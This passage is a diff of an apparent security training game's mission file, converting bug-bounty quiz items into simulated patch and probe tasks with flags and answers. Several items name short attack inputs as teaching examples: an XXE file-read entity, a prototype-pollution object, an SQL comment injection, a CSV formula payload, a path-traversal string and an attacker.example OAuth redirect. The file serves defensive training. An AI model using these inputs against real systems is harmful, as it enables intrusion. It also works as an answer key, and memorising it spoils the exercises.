+      "prompt": "[⚡ LIVE ACTION] Bounty #B-01 proved tenant 1042 can view invoice #1001. Enforce server-side ownership checks LIVE via \"patch api check-owner\"!",
       "answers": [
-        "idor",
-        "bola"
+        "fs{patch_api_owner}"
       ],
-      "hint": "Insecure Direct Object Reference (4 letters, or OWASP BOLA).",
-      "toolHint": "bounties",
-      "lesson": "Always verify object ownership server-side from the authenticated session token, never trusting client-supplied IDs."
+      "actionPatterns": [
+        "^patch\\s+api\\s+check-owner$"
+      ],
+      "actionExample": "patch api check-owner",
+      "hint": "Execute live command: patch api check-owner",
+      "toolHint": "patch",
+      "lesson": "Verify object ownership from the authenticated session token on every single API read/write."
     },
     {
       "num": 137,
@@ -2637,19 +4667,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #02: OAuth Open Redirect Token Theft",
-      "prompt": "Bounty Report #B-02: An OAuth login flow accepts any domain in \"?redirect_uri=https://attacker.example\" and sends the authorization code there. What strict allowlist control fixes this flaw?",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Bounty #02: Live OAuth Exact Redirect Allowlist",
+      "prompt": "[⚡ LIVE ACTION] Bounty #B-02 demonstrated OAuth authorization-code theft via unvalidated redirect_uri. Enforce exact callback allowlisting LIVE via \"patch oauth exact-redirect\"!",
       "answers": [
-        "exact match",
-        "allowlist",
-        "whitelist",
-        "strict allowlist",
-        "exact redirect_uri"
+        "fs{patch_oauth_redir}"
       ],
-      "hint": "Enforce an _____ match allowlist of registered callback URIs.",
-      "toolHint": "bounties",
-      "lesson": "OAuth providers must enforce exact string matching on registered redirect_uri values and require PKCE (S256)."
+      "actionPatterns": [
+        "^patch\\s+oauth\\s+exact-redirect$"
+      ],
+      "actionExample": "patch oauth exact-redirect",
+      "hint": "Execute live command: patch oauth exact-redirect",
+      "toolHint": "patch",
+      "lesson": "OAuth providers must enforce exact string matching on registered redirect_uri values plus PKCE."
     },
     {
       "num": 138,
@@ -2658,15 +4691,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "OSINT",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #03: Dangling CNAME Subdomain Takeover",
-      "prompt": "Bounty Report #B-03: \"promo.company.example\" has a DNS CNAME pointing to a deleted cloud hosting app, letting anyone claim that cloud app and serve phishing under company.example. Name this 2-word vulnerability.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Bounty #03: Live Dangling CNAME Subdomain Recon",
+      "prompt": "[OSINT/WEB LAB] Query \"dig promo.company.fs.local\" to uncover the dangling cloud CNAME takeover record and capture its AUDIT_FLAG!",
       "answers": [
-        "subdomain takeover"
+        "fs{dangling_cname_8821}"
       ],
-      "hint": "Two words: Subdomain ________.",
-      "toolHint": "bounties",
-      "lesson": "Always remove DNS CNAME/A records BEFORE decommissioning external SaaS, GitHub Pages, or cloud storage buckets."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: dig promo.company.fs.local",
+      "toolHint": "dig",
+      "lesson": "Always delete DNS CNAME/A records BEFORE decommissioning external SaaS or cloud apps."
     },
     {
       "num": 139,
@@ -2675,16 +4713,23 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #04: GraphQL Schema Exposure Triage",
-      "prompt": "Bounty Report #B-04: Sending \"{ __schema { types { name } } }\" to /graphql in production dumps every internal mutation and hidden admin query. What GraphQL feature must be disabled in production?",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Bounty #04: Live GraphQL Introspection Recon & Lock",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl http://10.10.50.90/graphql\" — schema introspection exposes InternalAdminReset! Disable introspection in production LIVE via \"patch graphql introspection=off\"!",
       "answers": [
-        "introspection",
-        "graphql introspection"
+        "fs{gql_introspect_90}",
+        "fs{patch_gql_nointro}"
       ],
-      "hint": "13-letter GraphQL schema discovery feature.",
-      "toolHint": "bounties",
-      "lesson": "Disable GraphQL introspection, enforce query depth/cost limits, and apply field-level authorization resolvers."
+      "actionPatterns": [
+        "^patch\\s+graphql\\s+introspection=off$"
+      ],
+      "actionExample": "patch graphql introspection=off",
+      "hint": "Step 1: curl http://10.10.50.90/graphql  |  Step 2: patch graphql introspection=off",
+      "toolHint": "patch",
+      "lesson": "Disable GraphQL introspection and enforce depth/cost limits plus field-level auth resolvers."
     },
     {
       "num": 140,
@@ -2693,19 +4738,23 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #05: Client-Side JS Secret Exposure",
-      "prompt": "Bounty Report #B-05: Automated triage spotted a live cloud storage secret key embedded inside \"/static/app.bundle.js\". What is the FIRST mandatory incident action BEFORE pushing a code cleanup commit?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Bounty #05: Live JS Bundle Key Leak & Rotation",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl http://10.10.50.90/static/app.bundle.js\" — a live storage secret leaked into frontend JS! Revoke & rotate the key FIRST LIVE via \"patch git rotate-key\"!",
       "answers": [
-        "revoke",
-        "rotate",
-        "revoke and rotate",
-        "rotate key",
-        "revoke key"
+        "fs{js_bundle_key_9042}",
+        "fs{patch_rotate_key}"
       ],
-      "hint": "6-letter word: Immediately ______ / rotate the exposed key.",
-      "toolHint": "bounties",
-      "lesson": "Git history and CDN caches preserve leaked keys forever — always revoke and rotate credentials first, then remove from code & move server-side."
+      "actionPatterns": [
+        "^patch\\s+git\\s+rotate-key$"
+      ],
+      "actionExample": "patch git rotate-key",
+      "hint": "Step 1: curl http://10.10.50.90/static/app.bundle.js  |  Step 2: patch git rotate-key",
+      "toolHint": "patch",
+      "lesson": "Always revoke and rotate leaked keys BEFORE scrubbing Git/CDN caches."
     },
     {
       "num": 141,
@@ -2714,16 +4763,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #06: Web Cache Poisoning Header Audit",
-      "prompt": "Bounty Report #B-06: A CDN caches a page keyed only by URL path, while the backend reflects unkeyed header \"X-Forwarded-Host\" into a <script src> tag, poisoning every visitor. What is this 3-word attack class?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Bounty #06: Live Web Cache Poisoning Header Audit",
+      "prompt": "[WEB RECON] Probe \"curl -i http://10.10.35.60/\" — spot the unkeyed X-Forwarded-Host reflection poisoning CDN responses and capture X-Cache-Flag!",
       "answers": [
-        "web cache poisoning",
-        "cache poisoning"
+        "fs{cache_poison_xfh}"
       ],
-      "hint": "Three words: Web _____ Poisoning.",
-      "toolHint": "bounties",
-      "lesson": "Ignore unkeyed forwarding headers in HTML link generation or include them explicitly in the CDN cache key."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: curl -i http://10.10.35.60/",
+      "toolHint": "curl",
+      "lesson": "Ignore unkeyed forwarding headers in HTML link generation or include them explicitly in CDN cache keys."
     },
     {
       "num": 142,
@@ -2732,21 +4785,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #07: Race Condition (TOCTOU) Double-Spend",
-      "prompt": "Bounty Report #B-07: Sending 20 concurrent HTTP/2 POST requests to \"/redeem-giftcard\" succeeds 6 times before the database updates \"used=true\". What database locking / concurrency control stops this TOCTOU race?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Bounty #07: Live CVSS v3.1 High-Severity Triage",
+      "prompt": "[BOUNTY LOGIC] Score a Race Condition financial double-spend using \"cvss AV:N/AC:H/PR:L/UI:N/S:U/C:N/I:H/A:N\" and submit the exact numeric Base Score!",
       "answers": [
-        "atomic transaction",
-        "row lock",
-        "select for update",
-        "unique constraint",
-        "transaction",
-        "optimistic locking",
-        "mutex"
+        "5.3",
+        "5.3 medium"
       ],
-      "hint": "Use an ______ transaction / SELECT FOR UPDATE row lock / unique constraint.",
-      "toolHint": "bounties",
-      "lesson": "Prevent financial race conditions with database-level unique constraints or atomic conditional UPDATE ... WHERE used=false."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cvss AV:N/AC:H/PR:L/UI:N/S:U/C:N/I:H/A:N",
+      "toolHint": "cvss",
+      "lesson": "Calculating exact CVSS v3.1 vectors aligns bounty rewards and remediation SLAs objectively."
     },
     {
       "num": 143,
@@ -2755,17 +4808,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #08: Dangerous CORS Reflection Combo",
-      "prompt": "Bounty Report #B-08: An authenticated banking API reflects any attacker \"Origin\" header into \"Access-Control-Allow-Origin\" AND also returns which boolean CORS header that allows cross-origin cookie theft?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Bounty #08: Live CORS Header Flag Extraction",
+      "prompt": "[WEB RECON] Probe \"curl -i http://10.10.50.90/api/me\" and extract the exact X-CORS-Audit FS{...} flag showing cross-origin credential reflection!",
       "answers": [
-        "access-control-allow-credentials",
-        "allow-credentials",
-        "credentials"
+        "fs{cors_reflect_creds}"
       ],
-      "hint": "Full header: Access-Control-Allow-___________: true",
-      "toolHint": "bounties",
-      "lesson": "Never reflect untrusted Origin headers when Access-Control-Allow-Credentials: true is enabled; compare against an exact allowlist."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: curl -i http://10.10.50.90/api/me",
+      "toolHint": "curl",
+      "lesson": "Comparing Origin against a strict static allowlist prevents cross-origin session theft."
     },
     {
       "num": 144,
@@ -2774,16 +4830,23 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #09: Mass Assignment Privilege Escalation",
-      "prompt": "Bounty Report #B-09: Updating profile settings via PUT /api/user accepts extra JSON field {\"role\":\"admin\"} and binds it directly to the ORM model. Name this 2-word OWASP API vulnerability.",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Bounty #09: Live Mass Assignment DTO Projection Patch",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl http://10.10.20.22/api/public/comments\" — raw DB models leak passwordHash & allow role mass assignment! Enforce strict DTO schemas LIVE via \"patch api dto-projection\"!",
       "answers": [
-        "mass assignment",
-        "bopla"
+        "fs{api3_excess_data}",
+        "fs{patch_api_dto}"
       ],
-      "hint": "Two words: ____ Assignment (OWASP API3 BOPLA).",
-      "toolHint": "bounties",
-      "lesson": "Use strict allowlisted DTO schemas (e.g., Zod/Pydantic) on every API write endpoint instead of binding raw request bodies to models."
+      "actionPatterns": [
+        "^patch\\s+api\\s+dto-projection$"
+      ],
+      "actionExample": "patch api dto-projection",
+      "hint": "Step 1: curl http://10.10.20.22/api/public/comments  |  Step 2: patch api dto-projection",
+      "toolHint": "patch",
+      "lesson": "Strict allowlisted DTO schemas stop both Mass Assignment and Excessive Data Exposure (OWASP API3)."
     },
     {
       "num": 145,
@@ -2792,18 +4855,21 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #10: XML External Entity (XXE) Remediation",
-      "prompt": "Bounty Report #B-10: An invoice XML parser resolves \"<!ENTITY xxe SYSTEM 'file:///etc/passwd'>\". What 3-letter XML feature must be disabled in the parser configuration to kill XXE completely?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "Bounty #10: Live CVSS v3.1 XXE File-Read Triage",
+      "prompt": "[BOUNTY LOGIC] Score an unauthenticated XXE local file read using \"cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N\" and submit the exact numeric Base Score!",
       "answers": [
-        "dtd",
-        "dtds",
-        "external entities",
-        "doctype"
+        "7.5",
+        "7.5 high"
       ],
-      "hint": "3-letter acronym for Document Type Definition.",
-      "toolHint": "bounties",
-      "lesson": "Disable DTD / DOCTYPE declarations and external entity resolution in every XML parser — or migrate data APIs to strict JSON."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N",
+      "toolHint": "cvss",
+      "lesson": "Unauthenticated high-confidentiality file reads score 7.5 High under CVSS v3.1."
     },
     {
       "num": 146,
@@ -2812,18 +4878,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #11: Second-Order SQL Injection Trace",
-      "prompt": "Bounty Report #B-11: A signup form safely stores username \"admin'--\" via parameterized SQL, but a nightly reporting job concatenates that stored username into raw SQL. What single coding rule stops BOTH first-order and second-order SQLi?",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Bounty #11: Live API Admin RBAC Enforcement (BFLA)",
+      "prompt": "[⚡ LIVE ACTION] Regular users reached DELETE /api/admin/users/42 because admin role middleware was missing! Enforce deny-by-default RBAC LIVE via \"patch api rbac-admin\"!",
       "answers": [
-        "parameterized queries",
-        "prepared statements",
-        "parameterized",
-        "bind parameters"
+        "fs{patch_api_rbac}"
       ],
-      "hint": "Use _____________ queries / prepared statements everywhere — even on DB-sourced values.",
-      "toolHint": "bounties",
-      "lesson": "Treat data read back from your own database as untrusted; use parameterized queries on every SQL statement without exception."
+      "actionPatterns": [
+        "^patch\\s+api\\s+rbac-admin$"
+      ],
+      "actionExample": "patch api rbac-admin",
+      "hint": "Execute live command: patch api rbac-admin",
+      "toolHint": "patch",
+      "lesson": "Enforce explicit role/capability RBAC middleware on every administrative endpoint (OWASP API5)."
     },
     {
       "num": 147,
@@ -2832,17 +4902,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #12: Prototype Pollution Hardening (JS/Node)",
-      "prompt": "Bounty Report #B-12: A recursive JSON merge utility lets attackers inject {\"__proto__\":{\"isAdmin\":true}}, polluting Object.prototype across the Node.js process. Which JS method creates a dictionary with NO prototype chain?",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Bounty #12: Live CSV Formula Neutralization Patch",
+      "prompt": "[⚡ LIVE ACTION] Neutralize spreadsheet formula payloads (=CMD|...) in admin CSV exports by prefixing leading =+-@ cells LIVE via \"patch csv escape-formula\"!",
       "answers": [
-        "object.create(null)",
-        "map",
-        "new map()"
+        "fs{patch_csv_escape}"
       ],
-      "hint": "JavaScript built-in: Object.create(____) (or Map).",
-      "toolHint": "bounties",
-      "lesson": "Reject __proto__, constructor, and prototype keys during recursive merges and store untrusted lookup dictionaries in Map or Object.create(null)."
+      "actionPatterns": [
+        "^patch\\s+csv\\s+escape-formula$"
+      ],
+      "actionExample": "patch csv escape-formula",
+      "hint": "Execute live command: patch csv escape-formula",
+      "toolHint": "patch",
+      "lesson": "Escaping leading =, +, -, @ characters protects analysts opening exported CSVs in Excel/Calc."
     },
     {
       "num": 148,
@@ -2851,19 +4926,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #13: SSRF DNS Rebinding Mitigation",
-      "prompt": "Bounty Report #B-13: An SSRF filter resolves a domain once (public IP passes), then fetch() resolves it a second time 10ms later to 127.0.0.1 (TTL=0). How do you defeat DNS rebinding cleanly?",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Bounty #13: Live Zip Slip Realpath Guard",
+      "prompt": "[⚡ LIVE ACTION] Harden archive extraction so \"../../../../etc/cron.d/\" traversal is blocked via canonical realpath validation LIVE using \"patch upload-zip check-realpath\"!",
       "answers": [
-        "pin ip",
-        "connect by ip",
-        "validate resolved ip",
-        "ip pinning",
-        "resolve once"
+        "fs{patch_zip_realpath}"
       ],
-      "hint": "Resolve DNS once, verify the IP is not private/loopback, and ___/connect directly to that validated IP.",
-      "toolHint": "bounties",
-      "lesson": "Pin the verified public IP directly in the outbound socket/dispatcher and block redirects to RFC1918/link-local/loopback CIDR ranges."
+      "actionPatterns": [
+        "^patch\\s+upload-zip\\s+check-realpath$"
+      ],
+      "actionExample": "patch upload-zip check-realpath",
+      "hint": "Execute live command: patch upload-zip check-realpath",
+      "toolHint": "patch",
+      "lesson": "Verify resolved realpath.startsWith(targetDir + sep) before writing any archive entry."
     },
     {
       "num": 149,
@@ -2872,17 +4950,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #14: Live CVSS v3.1 Base Score Triage",
-      "prompt": "Bounty Report #B-14: Use TerminalDeck's built-in CVSS calculator (\"cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H\") for an unauthenticated remote code execution vulnerability. Submit the exact numeric Base Score (e.g. 9.8).",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Bounty #14: Live CVSS v3.1 Critical RCE Scoring",
+      "prompt": "[BOUNTY LOGIC] Run built-in \"cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H\" for an unauthenticated RCE and submit the exact numeric Base Score!",
       "answers": [
         "9.8",
-        "9.8 critical",
-        "critical 9.8"
+        "9.8 critical"
       ],
-      "hint": "Run built-in tool: cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
       "toolHint": "cvss",
-      "lesson": "Accurate CVSS v3.1 scoring aligns bounty payouts, SLA patch deadlines, and executive risk communication cleanly."
+      "lesson": "Accurate CVSS v3.1 scoring drives critical 24-hour patch SLAs cleanly."
     },
     {
       "num": 150,
@@ -2891,16 +4973,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Crypto",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #15: Constant-Time HMAC Verification + World Key",
-      "prompt": "Bounty Report #B-15: Comparing HMAC/API secrets with \"===\" leaks timing byte-by-byte. Decode the bounty verification artifact \"VUh7WExNSEdaTUdfR1JOVl9MUH0=\" (b64dec -> atbash) to confirm constant-time security!",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "Bounty #15: Constant-Time HMAC Artifact Unwrap",
+      "prompt": "[CRYPTO LAB] Decode the constant-time verification artifact \"VUh7WExNSEdaTUdfR1JOVl9MUH0=\" (b64dec -> atbash) offline!",
       "answers": [
         "fs{constant_time_ok}",
         "constant_time_ok"
       ],
-      "hint": "Run built-in tools: b64dec <token> -> atbash <output>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: b64dec <token> -> atbash <output>",
       "toolHint": "b64dec",
-      "lesson": "Always verify HMAC signatures and secret tokens with crypto.timingSafeEqual() to eliminate timing side-channel leaks."
+      "lesson": "Always compare HMAC tags with crypto.timingSafeEqual() to eliminate timing side-channels."
     },
     {
       "num": 151,
@@ -2909,17 +4996,20 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #16: Clickjacking Framing Defense",
-      "prompt": "Bounty Report #B-16: An attacker embeds a fintech account-deletion page inside an invisible <iframe> to trick users into clicking \"Delete Account\". Which CSP directive (frame-_________) blocks all cross-origin framing?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Bounty #16: Live Host Header Poisoning Recon",
+      "prompt": "[WEB RECON] Probe \"curl http://10.10.50.90/forgot-password\" to catch Host-header password-reset poisoning and capture its auditFlag!",
       "answers": [
-        "frame-ancestors",
-        "frame-ancestors none",
-        "x-frame-options"
+        "fs{host_hdr_poison_90}"
       ],
-      "hint": "CSP directive starting with frame-...",
-      "toolHint": "bounties",
-      "lesson": "Set Content-Security-Policy: frame-ancestors 'none' alongside X-Frame-Options: DENY on all sensitive pages."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: curl http://10.10.50.90/forgot-password",
+      "toolHint": "curl",
+      "lesson": "Generate reset and OAuth links strictly from a configured base URL constant, never req.headers.host."
     },
     {
       "num": 152,
@@ -2928,19 +5018,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #17: Exposed .git/HEAD Repository Leak",
-      "prompt": "Bounty Report #B-17: Visiting https://shop.example/.git/HEAD returns \"ref: refs/heads/main\", letting anyone dump the full private source code. What web server rule immediately seals this exposure?",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Bounty #17: Live Host Header Hardcode Fix",
+      "prompt": "[⚡ LIVE ACTION] Patch the password-reset link builder to use a configured base URL instead of Host header LIVE via \"patch host-header hardcode\"!",
       "answers": [
-        "deny .git",
-        "block .git",
-        "404",
-        "403",
-        "remove .git"
+        "fs{patch_host_hardcode}"
       ],
-      "hint": "Deny/block public HTTP access to dot-directories (/.git) and never deploy .git folders to webroot.",
-      "toolHint": "bounties",
-      "lesson": "Configure Nginx/Apache to deny all hidden dotfiles (/\\.) and deploy clean build artifacts without .git history."
+      "actionPatterns": [
+        "^patch\\s+host-header\\s+hardcode$"
+      ],
+      "actionExample": "patch host-header hardcode",
+      "hint": "Execute live command: patch host-header hardcode",
+      "toolHint": "patch",
+      "lesson": "Hardcoding/allowlisting the canonical domain neutralizes password-reset link hijacking."
     },
     {
       "num": 153,
@@ -2949,15 +5042,23 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #18: Missing Cookie HttpOnly Flag",
-      "prompt": "Bounty Report #B-18: A session cookie lacks a critical flag, allowing any XSS script to read it via document.cookie. Name this 8-letter cookie security attribute.",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Bounty #18: Live SVG Inline Upload Recon & Fix",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl -i http://10.10.50.90/uploads/avatar.svg\" — SVG is served inline! Force safe download/rasterization LIVE via \"patch svg attachment\"!",
       "answers": [
-        "httponly"
+        "fs{svg_inline_90}",
+        "fs{patch_svg_attach}"
       ],
-      "hint": "8-letter cookie flag combining HTTP + Only.",
-      "toolHint": "bounties",
-      "lesson": "Mark all authentication cookies HttpOnly; Secure; SameSite=Lax (or Strict) so JavaScript can never exfiltrate them."
+      "actionPatterns": [
+        "^patch\\s+svg\\s+attachment$"
+      ],
+      "actionExample": "patch svg attachment",
+      "hint": "Step 1: curl -i http://10.10.50.90/uploads/avatar.svg  |  Step 2: patch svg attachment",
+      "toolHint": "patch",
+      "lesson": "SVGs are executable XML — serve them as attachment from a sandbox domain or convert to PNG/WebP."
     },
     {
       "num": 154,
@@ -2966,17 +5067,23 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #19: CSRF SameSite Cookie Attribute",
-      "prompt": "Bounty Report #B-19: A cross-site POST form silently triggers an email change because the session cookie is sent on third-party requests. Which 8-letter cookie attribute (Strict/Lax) blocks cross-site CSRF cookies?",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Bounty #19: Live Open Redirect Recon & Fix",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl -i http://10.10.50.90/logout?next=https://evil.test\" — it redirects externally! Restrict redirects to relative paths LIVE via \"patch redirect relative\"!",
       "answers": [
-        "samesite",
-        "samesite=strict",
-        "samesite=lax"
+        "fs{open_redir_302}",
+        "fs{patch_redir_rel}"
       ],
-      "hint": "8-letter attribute: Same____.",
-      "toolHint": "bounties",
-      "lesson": "Combine SameSite=Lax/Strict cookies with server-validated synchronizer CSRF tokens for layered anti-CSRF defense."
+      "actionPatterns": [
+        "^patch\\s+redirect\\s+relative$"
+      ],
+      "actionExample": "patch redirect relative",
+      "hint": "Step 1: curl -i http://10.10.50.90/logout?next=https://evil.test  |  Step 2: patch redirect relative",
+      "toolHint": "patch",
+      "lesson": "Allowing only relative paths starting with a single \"/\" eliminates phishing open redirects."
     },
     {
       "num": 155,
@@ -2985,18 +5092,23 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #20: Sensitive Data in URL Query String",
-      "prompt": "Bounty Report #B-20: Password reset tokens appear in \"/reset?token=secret123\", leaking via browser history, server logs, and Referer headers. Which HTTP method & location should carry secrets instead of GET query strings?",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Bounty #20: Live Verbose Debug Trace Recon & Off",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl http://10.10.50.90/debug/trace\" — full stack traces & SQL paths leak on 500! Disable DEBUG mode LIVE via \"patch debug off\"!",
       "answers": [
-        "post body",
-        "post",
-        "header",
-        "authorization header"
+        "fs{debug_stack_500}",
+        "fs{patch_debug_off}"
       ],
-      "hint": "Send tokens inside a ____ body or Authorization header, never in URL query params.",
-      "toolHint": "bounties",
-      "lesson": "URL query parameters are logged in proxies, CDNs, and Referer headers; pass credentials exclusively in POST bodies or headers."
+      "actionPatterns": [
+        "^patch\\s+debug\\s+off$"
+      ],
+      "actionExample": "patch debug off",
+      "hint": "Step 1: curl http://10.10.50.90/debug/trace  |  Step 2: patch debug off",
+      "toolHint": "patch",
+      "lesson": "Disable debug mode in production and return sanitized error IDs while logging details server-side."
     },
     {
       "num": 156,
@@ -3005,18 +5117,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #21: Open Redirect Phishing Pivot",
-      "prompt": "Bounty Report #B-21: Visiting \"/logout?next=https://evil.tld\" redirects victims smoothly from a trusted domain to a credential harvester. What path format should \"?next=\" restrict redirects to?",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Bounty #21: Live Reset Token CSPRNG Upgrade",
+      "prompt": "[⚡ LIVE ACTION] Replace predictable 4-digit password reset codes with 128-bit CSPRNG tokens LIVE via \"patch reset csprng\"!",
       "answers": [
-        "relative path",
-        "relative",
-        "same-origin",
-        "allowlist"
+        "fs{patch_reset_csprng}"
       ],
-      "hint": "Allow only ________ paths starting with a single \"/\" (rejecting \"//evil.tld\" and full external URLs).",
-      "toolHint": "bounties",
-      "lesson": "Validate redirect destinations against strict relative paths or an explicit domain allowlist to stop open-redirect phishing."
+      "actionPatterns": [
+        "^patch\\s+reset\\s+csprng$"
+      ],
+      "actionExample": "patch reset csprng",
+      "hint": "Execute live command: patch reset csprng",
+      "toolHint": "patch",
+      "lesson": "Always generate reset tokens with >= 128 bits from crypto.randomBytes and expire in 15 minutes."
     },
     {
       "num": 157,
@@ -3025,17 +5141,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #22: Password Reset Token Entropy",
-      "prompt": "Bounty Report #B-22: Password reset codes are 4-digit numbers (0000–9999) with no rate limit, crackable in under 2 seconds. Name the cryptographic generator requirement (CS____) needed for unguessable tokens.",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Bounty #22: Live Generic Login Error Hardening",
+      "prompt": "[⚡ LIVE ACTION] Stop account enumeration (\"User not found\" vs \"Wrong password\") by enforcing uniform generic auth responses LIVE via \"patch error generic\"!",
       "answers": [
-        "csprng",
-        "randombytes",
-        "cryptographically secure"
+        "fs{patch_error_generic}"
       ],
-      "hint": "6-letter acronym: Cryptographically Secure Pseudo-Random Number Generator.",
-      "toolHint": "bounties",
-      "lesson": "Generate reset tokens with >= 128 bits from a CSPRNG (crypto.randomBytes), expire in 15 minutes, and rate-limit strictly."
+      "actionPatterns": [
+        "^patch\\s+error\\s+generic$"
+      ],
+      "actionExample": "patch error generic",
+      "hint": "Execute live command: patch error generic",
+      "toolHint": "patch",
+      "lesson": "Uniform authentication error messages and consistent hashing latency stop automated email harvesting."
     },
     {
       "num": 158,
@@ -3044,17 +5165,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #23: Verbose Stack Trace Disclosure",
-      "prompt": "Bounty Report #B-23: Triggering an invalid ID returns a full Node.js/Python stack trace showing internal file paths, ORM versions, and SQL snippets. What runtime mode must be disabled in production?",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Bounty #23: Live OTP Brute-Force Rate Limit",
+      "prompt": "[⚡ LIVE ACTION] Cap 6-digit OTP verification at 5 tries with exponential lockout LIVE via \"patch rate-limit otp\"!",
       "answers": [
-        "debug",
-        "debug mode",
-        "stack trace"
+        "fs{patch_rl_otp}"
       ],
-      "hint": "5-letter setting: DEBUG=false.",
-      "toolHint": "bounties",
-      "lesson": "Disable debug mode in production; log detailed traces server-side while returning generic sanitized error IDs to clients."
+      "actionPatterns": [
+        "^patch\\s+rate-limit\\s+otp$"
+      ],
+      "actionExample": "patch rate-limit otp",
+      "hint": "Execute live command: patch rate-limit otp",
